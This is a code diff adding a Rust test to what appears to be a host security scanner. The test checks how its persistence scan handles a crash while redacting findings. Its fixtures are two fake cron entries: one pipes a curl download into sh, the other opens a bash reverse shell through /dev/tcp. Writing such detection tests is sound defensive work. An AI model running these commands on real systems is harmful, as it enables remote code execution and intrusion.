@@ -449,3 +449,29 @@ fn no_mix_of_the_forms_that_are_hidden_makes_the_hiding_crash() {
         assert!(shown.is_ok(), "the hiding crashed on {line:?}");
     }
 }
+
+#[test]
+fn a_text_whose_hiding_crashes_is_left_out_and_the_rest_of_the_report_is_kept() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/cron.d/one", "* * * * * root curl -s http://198.51.100.7/ZqCRASH | sh\n");
+    write(root, "/etc/cron.d/two", "* * * * * root bash -i >& /dev/tcp/198.51.100.8/4444 0>&1\n");
+    let scan = |crash: Option<&str>| {
+        let mut opts = ScanOptions { modules: vec![ModuleId::Persistence], ..ScanOptions::default() };
+        opts.time.test_redaction_crash = crash.map(str::to_string);
+        run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {})
+    };
+    let plain = scan(None);
+    assert!(plain.failed_steps.is_empty(), "{:?}", plain.failed_steps);
+    let report = scan(Some("ZqCRASH"));
+    let json = serde_json::to_string(&report).expect("json");
+    assert!(!json.contains("ZqCRASH"), "the original text is nowhere in the report");
+    assert!(json.contains(scanner::redact::UNCHECKED));
+    // the other finding is there as it was
+    assert!(report.findings.iter().any(|f| f.evidence.contains("198.51.100.8")), "{:?}", report.findings);
+    assert_eq!(report.findings.len(), plain.findings.len());
+    // the report is incomplete, says which step, and makes no baseline
+    assert_eq!(report.failed_steps, [scanner::scan::HIDING_FAILED]);
+    assert!(report.incomplete().is_some_and(|why| why.contains(scanner::scan::HIDING_FAILED)));
+    assert!(report.kept_from_a_baseline().contains(&scanner::scan::HIDING_FAILED));
+}
